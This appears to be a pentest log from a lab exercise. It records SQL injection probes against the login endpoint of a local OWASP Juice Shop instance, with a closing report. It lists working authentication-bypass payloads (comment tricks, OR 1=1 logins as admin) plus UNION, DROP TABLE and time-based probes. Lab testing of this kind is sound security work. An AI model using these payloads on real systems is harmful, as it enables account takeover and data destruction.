@@ -1,0 +1,80 @@
+==============================================================================
+TAREFA 2 - PTES SQL Injection Testing - Login Bender (sondagem ampla)
+Alvo: http://localhost:3000/rest/user/login  |  conta: bender@juice-sh.op
+==============================================================================
+[info] baseline de latencia: 0.019s
+[info] comportamento esperado para entrada invalida: HTTP 401 'Invalid email or password.'
+
+ #  STATUS   TEMPO  RESULTADO
+------------------------------------------------------------------------------
+[ok]  1     401   0.02s  esperado (rejeitado 401)
+        payload: 'bender@juice-sh.op'
+[!]  2     200   0.03s  AUTENTICOU_SEM_SENHA->bender@juice-sh.op
+        payload: "bender@juice-sh.op'--"
+[!]  3     500   0.02s  VAZOU_DETALHE_INTERNO HTTP_500
+        payload: "bender@juice-sh.op'#"
+[!]  4     200   0.02s  AUTENTICOU_SEM_SENHA->bender@juice-sh.op
+        payload: "bender@juice-sh.op'/*"
+[!]  5     200   0.02s  AUTENTICOU_SEM_SENHA->bender@juice-sh.op
+        payload: "bender@juice-sh.op';--"
+[!]  6     200   0.02s  AUTENTICOU_SEM_SENHA->admin@juice-sh.op
+        payload: "' OR 1=1--"
+[ok]  7     401   0.02s  esperado (rejeitado 401)
+        payload: "' OR '1'='1"
+[!]  8     200   0.02s  AUTENTICOU_SEM_SENHA->admin@juice-sh.op
+        payload: "bender@juice-sh.op' OR '1'='1'--"
+[!]  9     200   0.03s  AUTENTICOU_SEM_SENHA->admin@juice-sh.op
+        payload: "admin' OR '1'='1'--"
+[!] 10     500   0.02s  VAZOU_DETALHE_INTERNO HTTP_500
+        payload: "') OR ('1'='1'--"
+[!] 11     500   0.02s  VAZOU_DETALHE_INTERNO HTTP_500
+        payload: "bender@juice-sh.op'"
+[ok] 12     401   0.02s  esperado (rejeitado 401)
+        payload: 'bender@juice-sh.op"'
+[ok] 13     401   0.02s  esperado (rejeitado 401)
+        payload: 'bender@juice-sh.op\\'
+[!] 14     500   0.02s  VAZOU_DETALHE_INTERNO HTTP_500
+        payload: "'"
+[ok] 15     401   0.02s  esperado (rejeitado 401)
+        payload: "';"
+[!] 16     500   0.02s  VAZOU_DETALHE_INTERNO HTTP_500
+        payload: "' UNION SELECT 1--"
+[!] 17     500   0.03s  VAZOU_DETALHE_INTERNO HTTP_500
+        payload: "' UNION SELECT 1,2,3,4,5,6,7,8,9--"
+[ok] 18     401   0.03s  esperado (rejeitado 401)
+        payload: "'; DROP TABLE Users;--"
+[ok] 19     401   0.02s  esperado (rejeitado 401)
+        payload: 'bender@juice-sh.op%27--'
+[!] 20     500   0.04s  VAZOU_DETALHE_INTERNO HTTP_500
+        payload: "bender@juice-sh.op' OR SLEEP(3)--"
+[ok] 21     401   0.31s  esperado (rejeitado 401)
+        payload: "bender@juice-sh.op' AND 1=randomblob(100000000)--"
+
+==============================================================================
+RELATORIO (PTES)
+==============================================================================
+Total de sondas enviadas: 21
+
+1) Autenticacao bem-sucedida SEM senha valida: 6 caso(s)
+     - "bender@juice-sh.op'--"  ->  autenticado como bender@juice-sh.op
+     - "bender@juice-sh.op'/*"  ->  autenticado como bender@juice-sh.op
+     - "bender@juice-sh.op';--"  ->  autenticado como bender@juice-sh.op
+     - "' OR 1=1--"  ->  autenticado como admin@juice-sh.op
+     - "bender@juice-sh.op' OR '1'='1'--"  ->  autenticado como admin@juice-sh.op
+     - "admin' OR '1'='1'--"  ->  autenticado como admin@juice-sh.op
+   Conta-alvo bender@juice-sh.op comprometida? SIM
+
+2) Comportamento anomalo (500 / vazamento / atraso): 7 caso(s)
+     - "bender@juice-sh.op'#"  ->  VAZOU_DETALHE_INTERNO HTTP_500
+     - "') OR ('1'='1'--"  ->  VAZOU_DETALHE_INTERNO HTTP_500
+     - "bender@juice-sh.op'"  ->  VAZOU_DETALHE_INTERNO HTTP_500
+     - "'"  ->  VAZOU_DETALHE_INTERNO HTTP_500
+     - "' UNION SELECT 1--"  ->  VAZOU_DETALHE_INTERNO HTTP_500
+     - "' UNION SELECT 1,2,3,4,5,6,7,8,9--"  ->  VAZOU_DETALHE_INTERNO HTTP_500
+     - "bender@juice-sh.op' OR SLEEP(3)--"  ->  VAZOU_DETALHE_INTERNO HTTP_500
+
+CONCLUSAO (PTES):
+  O endpoint de login e injetavel por SQL. Multiplas sondas obtiveram
+  autenticacao sem senha valida, incluindo a conta-alvo Bender, e varias
+  entradas produziram erros 500 com vazamento de detalhes internos do BD.
+  Veredito experimental: VERDADEIRO POSITIVO.
